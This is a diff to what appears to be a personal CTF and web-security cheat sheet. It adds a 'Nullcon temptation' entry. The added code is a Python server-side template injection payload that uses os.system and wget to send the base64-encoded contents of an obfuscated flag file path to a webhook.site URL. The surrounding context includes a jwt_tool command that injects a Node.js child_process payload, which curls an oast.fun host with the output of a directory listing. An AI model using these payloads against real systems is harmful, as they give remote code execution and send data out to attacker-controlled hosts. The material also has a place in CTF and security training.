@@ -77,8 +77,13 @@ Commands:
     ./jwt_tool.py -r request.txt -X k -pk public.key -I -pc username -pv "#{function(){localLoad=global.process.mainModule.constructor._load;sh=localLoad(\"child_process\").exec('curl https://cstlob08cumtciu1c120pntk5xenz99i6.oast.fun?=\`ls /|base64\`')}()}"
     ```
 
-Collaborator labs<br>`find . -type f -exec grep -H --colour=always '(Pro)' {} ';'`
+- Nullcon *temptation*.
+    ```sh
+    ${__import__('os').system('wget --post-data "c=$(cat $(echo L3RtcC9mbGFnLnR4dA== | base64 -d) | base64 -w 0)" https://webhook.site/53575034-d72b-47ed-b9a2-a475bd768516')}
+    ```
 
+
+Collaborator labs<br>`find . -type f -exec grep -H --colour=always '(Pro)' {} ';'`
 
 
 Apple's annoying certificate pinning:
